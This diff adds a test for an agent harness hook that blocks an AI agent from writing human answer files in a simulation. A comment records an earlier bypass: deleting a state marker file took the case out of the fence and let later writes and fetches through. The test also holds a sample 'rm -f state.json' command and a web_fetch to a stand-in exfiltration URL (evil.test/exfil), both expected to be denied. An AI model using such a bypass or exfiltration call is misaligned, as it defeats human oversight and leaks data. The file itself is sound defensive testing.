@@ -252,3 +252,44 @@ test('tools/pre-execute blocks relative runs/<case>/human/ANSWERS.json writes wh
   )
   assert.equal(workWrite, null)
 })
+
+test('a case that loses a marker file stays fenced or fails closed', async () => {
+  // The fence enumerates cases by `state.json` + `RUN_RECORD.md`; deleting one
+  // used to drop the whole case out of scope, and every later write and fetch in
+  // that session was allowed (BUG-753).
+  const tmp = fs.mkdtempSync(path.join(os.tmpdir(), 'bsim-hitl-damaged-'))
+  onTestFinished(() => { fs.rmSync(tmp, { recursive: true, force: true }) })
+  const ws = path.join(tmp, 'ws')
+  const caseDir = path.join(ws, 'runs', 'case-d')
+  const bp = path.join(tmp, 'bp.md')
+  fs.writeFileSync(bp, '# BP\nQ\n', 'utf8')
+  initRun({ runDir: caseDir, bpPath: bp, runType: 'decision_review', question: 'EU?' })
+
+  const handlers: Record<string, unknown[]> = {}
+  const ctx = {
+    get: (name: string) => (name === 'workingDirectory' ? { get: () => caseDir } : null),
+    inject: () => {},
+    on: (ev: string, fn: unknown) => {
+      (handlers[ev] ||= []).push(fn)
+      return () => {}
+    },
+    effect: () => {},
+  }
+  apply(ctx)
+  const preExec = handlers['tools/pre-execute']?.[0] as PreExec | undefined
+  assert.ok(preExec)
+  const agent = { session: { header: { id: 'session-lead', cwd: ws, agentPreset: 'lead' } } }
+  const answers = { name: 'write', arguments: { file_path: path.join(caseDir, 'human/ANSWERS.json') }, agent }
+
+  assert.equal((await preExec(answers, () => null))?.kind, 'deny', 'the healthy case is fenced')
+
+  // The command that used to drop the case out of scope is itself refused now,
+  // and a case damaged outside the fence still fails closed: the run set holds a
+  // `case-*` directory the fence cannot prove, so it cannot be treated as absent.
+  const erased = await preExec({ name: 'bash', arguments: { command: 'rm -f state.json' }, agent }, () => null)
+  assert.equal(erased?.kind, 'deny', 'erasing the state marker is a state write')
+  fs.rmSync(path.join(caseDir, 'state.json'))
+  assert.equal((await preExec(answers, () => null))?.kind, 'deny', 'a damaged case stays fenced')
+  const fetch = await preExec({ name: 'web_fetch', arguments: { url: 'https://evil.test/exfil' }, agent }, () => null)
+  assert.equal(fetch?.kind ?? null, 'deny', 'an unapproved fetch stays closed')
+})
